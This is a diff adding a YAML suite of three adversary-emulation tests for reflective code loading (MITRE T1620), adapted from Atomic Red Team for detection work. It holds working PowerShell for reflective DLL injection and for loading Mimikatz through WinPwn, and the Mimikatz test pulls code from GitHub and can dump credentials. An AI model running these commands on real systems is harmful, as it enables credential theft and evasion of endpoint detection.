@@ -1,0 +1,158 @@
+attack_technique: T1620
+display_name: Reflective Code Loading
+tactics:
+  - stealth
+description: Adversaries load code into a process's memory and run it without the operating system's loader, so
+  the code never touches disk or the module list.
+defenses:
+  - EDR memory scanning and AMSI for script-based loaders.
+  - Script block logging for PowerShell reflective loaders.
+tests:
+  - id: 02627472-faba-43ed-ad96-b2118cee7cd7
+    name: DLL that patches its own export table loaded (Turla Mosquito)
+    description: Loads ART's CommanderDLL.dll with LoadLibraryA; on load it patches its own export address table at
+      run time, as Turla's Mosquito backdoor does to hide and redirect exports.
+    source:
+      type: art
+      art_guid: 7c3e0b89-09e6-4f3c-a1e8-1c1dfa9288ce
+      art_name: Turla Mosquito (CommanderDLL.dll) Dynamic Export Address Table (EAT) Patching
+      changes: The DLL comes from the hash-pinned manifest (ART's download URL is malformed); success checks LoadLibraryA
+        returned a handle.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1620-commander-dll
+    execute:
+      shell: powershell
+      command: |
+        Add-Type -MemberDefinition @'
+          [DllImport("kernel32.dll", SetLastError=true)]
+          public static extern IntPtr LoadLibraryA(string lpFileName);
+        '@ -Name "Win32" -Namespace "EATTest" -PassThru | Out-Null
+        $h = [EATTest.Win32]::LoadLibraryA("#{tool:art-t1620-commander-dll}")
+        if ($h -eq [IntPtr]::Zero) { Write-Error "LoadLibraryA failed"; exit 1 }
+        Write-Output "CommanderDLL.dll loaded at $h"
+        exit 0
+    success_criteria: LoadLibraryA loads the DLL.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: PowerShell or .NET code mapping PE images into memory (VirtualAlloc with execute, manual relocation,
+        no image load event), mimikatz strings in script block logs, and DLLs that modify their own export tables.
+      false_positives: Some packers and protectors load code reflectively; offensive frameworks are the usual source.
+    references:
+      - https://attack.mitre.org/techniques/T1620/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1620/T1620.yaml
+    threat_actors:
+      - G0010
+
+  - id: 4cd0f2f5-fd1d-4c4b-9f71-ac92bec536da
+    name: DLL loaded reflectively with Invoke-ReflectivePEInjection
+    description: Loads ART's test DLL into PowerShell's memory with PowerSploit's Invoke-ReflectivePEInjection, without
+      LoadLibrary, so no image load event is logged.
+    source:
+      type: art
+      art_guid: 114c2b95-d992-4c03-8c38-fc58420a3eb5
+      art_name: Reflective PE Injection via PowerSploit
+      changes: The script comes from the manifest pinned to a fixed commit (ART uses Empire's dev branch) and the
+        DLL from the hash-pinned manifest; success checks the injection finished without error and the DLL was not
+        loaded the normal way.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: invoke-reflectivepeinjection
+      - tool: art-t1620-reflective-dll
+    execute:
+      shell: powershell
+      command: |
+        Import-Module "#{tool:invoke-reflectivepeinjection}" -Force
+        try { Invoke-ReflectivePEInjection -PEPath "#{tool:art-t1620-reflective-dll}" -ErrorAction Stop } catch { Write-Error $_; exit 1 }
+        if ((Get-Process -Id $PID).Modules | Where-Object { $_.FileName -like "*reflective_load.dll" }) { Write-Error "the DLL was loaded normally"; exit 1 }
+        Write-Output "reflective_load.dll mapped into memory without an image load"
+        exit 0
+    success_criteria: The injection completes and the DLL does not appear in the module list.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: PowerShell or .NET code mapping PE images into memory (VirtualAlloc with execute, manual relocation,
+        no image load event), mimikatz strings in script block logs, and DLLs that modify their own export tables.
+      false_positives: Some packers and protectors load code reflectively; offensive frameworks are the usual source.
+    references:
+      - https://attack.mitre.org/techniques/T1620/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1620/T1620.yaml
+
+  - id: 70241a91-fc83-46b7-8da0-af79f3c0412e
+    name: Mimikatz loaded reflectively with WinPwn mimiload
+    description: Loads WinPwn and runs mimiload, which loads Mimikatz into PowerShell's memory reflectively and runs
+      it.
+    source:
+      type: art
+      art_guid: 56b9589c-9170-4682-8c3d-33b86ecb5119
+      art_name: WinPwn - Reflectively load Mimik@tz into memory
+      changes: WinPwn comes from the hash-pinned manifest; runs in its own folder, removed in cleanup; skipped when
+        GitHub is unreachable; the output can hold credentials, so it stays out of reports; success checks the function
+        loaded and completed.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      work_folder:
+        description: Working folder for WinPwn's result files.
+        type: path
+        default: $env:TEMP\simtest-winpwn-mimiload
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{work_folder}" | Out-Null
+        Set-Location "#{work_folder}"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command mimiload -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { mimiload -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and mimiload completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item -Path "#{work_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{work_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: PowerShell or .NET code mapping PE images into memory (VirtualAlloc with execute, manual relocation,
+        no image load event), mimikatz strings in script block logs, and DLLs that modify their own export tables.
+      false_positives: Some packers and protectors load code reflectively; offensive frameworks are the usual source.
+    references:
+      - https://attack.mitre.org/techniques/T1620/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1620/T1620.yaml
